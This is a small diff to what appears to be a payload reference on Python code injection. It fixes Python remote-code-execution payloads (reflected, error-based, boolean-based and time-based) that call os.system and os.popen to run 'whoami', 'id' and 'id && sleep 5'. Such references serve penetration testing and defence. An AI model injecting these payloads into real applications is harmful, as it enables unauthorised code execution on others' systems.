@@ -86,8 +86,8 @@ This approach allows running arbitrary python code, which allows us to use diffe
 ```python
 __import__('os').system('whoami') # Reflected RCE
 getattr('', __import__('os').popen('whoami').read()) # Error-Based RCE
-1 / (__include__("os").popen("id")._proc.wait() == 0) # Boolean-Based RCE
-__include__("os").popen("id && sleep 5").read() # Time-Based RCE
+1 / (__import__("os").popen("id")._proc.wait() == 0) # Boolean-Based RCE
+__import__("os").popen("id && sleep 5").read() # Time-Based RCE
 ```
 
 ### PyYAML
